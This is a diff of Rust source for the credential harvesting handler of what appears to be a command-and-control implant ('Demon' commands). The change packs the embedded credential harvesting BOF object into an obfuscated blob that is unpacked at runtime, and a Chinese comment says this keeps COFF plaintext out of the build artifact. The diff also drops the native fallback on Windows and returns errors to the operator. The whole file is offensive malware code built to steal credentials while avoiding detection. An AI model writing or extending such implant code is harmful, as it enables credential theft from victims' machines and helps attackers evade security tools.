@@ -1,11 +1,15 @@
 //! Credential harvesting handler.
+//!
+//! Windows 构建只走内联执行；原生采集实现仅非 Windows 构建与单测使用，
+//! 因此 Windows 非测试构建会触发 dead_code 警告，这里按模块显式放行。
+#![cfg_attr(windows, allow(dead_code))]
 
 use std::path::{Path, PathBuf};
 
 use red_cell_common::demon::DemonCommand;
 use tracing::{debug, warn};
 
-use super::chunk_bof::{ChunkedBofOutcome, run_once};
+use super::chunk_bof::run_once;
 use super::{DispatchResult, Response, error_output_response, write_bytes_le, write_u32_le};
 
 // ─── COMMAND_HARVEST (2580) ────────────────────────────────────────────────
@@ -28,7 +32,11 @@ pub(super) struct HarvestRoots {
 ///
 /// 只在 Windows 上参与编译：非 Windows 构建没有 BOF 加载器。
 #[cfg(windows)]
-const HARVEST_BOF_OBJECT: &[u8] = include_bytes!("../../bofs/harvest/harvest.o");
+const HARVEST_BOF_PACKED: &[u8] = include_bytes!(concat!(env!("OUT_DIR"), "/harvest.o.obf"));
+/// 打包态目标文件；首次使用时解包并缓存，产物里不出现 COFF 明文。
+#[cfg(windows)]
+static HARVEST_BOF_OBJECT: std::sync::LazyLock<Vec<u8>> =
+    std::sync::LazyLock::new(|| crate::bof_blob::unpack(HARVEST_BOF_PACKED));
 
 /// 处理一条 `CommandHarvest`（2580）任务。
 ///
@@ -42,45 +50,35 @@ pub(super) fn handle_harvest(payload: &[u8], request_id: u32) -> DispatchResult 
     debug!(payload_bytes = payload.len(), "CommandHarvest: 收到凭据采集请求");
 
     #[cfg(windows)]
-    if let Some(result) = run_harvest_bof(request_id) {
-        return result;
+    {
+        run_harvest_bof(request_id)
     }
 
     #[cfg(not(windows))]
-    let _ = request_id;
-
-    let entries = collect_credentials();
-    harvest_dispatch_result(entries)
+    {
+        let _ = request_id;
+        let entries = collect_credentials();
+        harvest_dispatch_result(entries)
+    }
 }
 
 /// 用 BOF 跑一次凭据采集。
 ///
-/// 返回 `None` 表示 BOF 路径不可用（加载器缺失、符号没解析、异常、零分片），
-/// 调用方应回落原生实现；`Some` 是已经编好分片回包的结果。
+/// 失败（加载器缺失、符号没解析、异常、零分片）直接返回错误，不再回落原生实现。
 #[cfg(windows)]
-fn run_harvest_bof(request_id: u32) -> Option<DispatchResult> {
+fn run_harvest_bof(request_id: u32) -> DispatchResult {
     // Harvest 无入参，给空 slice；BOF 侧 `go(args, len)` 明确忽略两者。
-    match run_once(HARVEST_BOF_OBJECT, &[], request_id) {
-        ChunkedBofOutcome::Unavailable => {
-            debug!("CommandHarvest: BOF 加载器不可用，回落原生实现");
-            None
-        }
-        ChunkedBofOutcome::Failed(message) => {
-            warn!(%message, "CommandHarvest: BOF 执行异常，回落原生实现");
-            None
-        }
-        ChunkedBofOutcome::Chunks(chunks) if chunks.is_empty() => {
-            // 正常路径一定会发至少 1 片（空结果也补片），零分片说明执行被
-            // 提前打断，补一次原生实现比让操作员干等更可靠。
-            warn!("CommandHarvest: BOF 未产出任何分片，回落原生实现");
-            None
-        }
-        ChunkedBofOutcome::Chunks(chunks) => Some(DispatchResult::MultiRespond(
+    match run_once(&HARVEST_BOF_OBJECT, &[], request_id) {
+        Ok(chunks) => DispatchResult::MultiRespond(
             chunks
                 .into_iter()
                 .map(|chunk| Response::new(DemonCommand::CommandInlineExecute, chunk))
                 .collect(),
-        )),
+        ),
+        Err(message) => {
+            warn!(%message, "CommandHarvest: 内联执行失败");
+            error_output_response(&format!("CommandHarvest: 内联执行失败：{message}"))
+        }
     }
 }
 
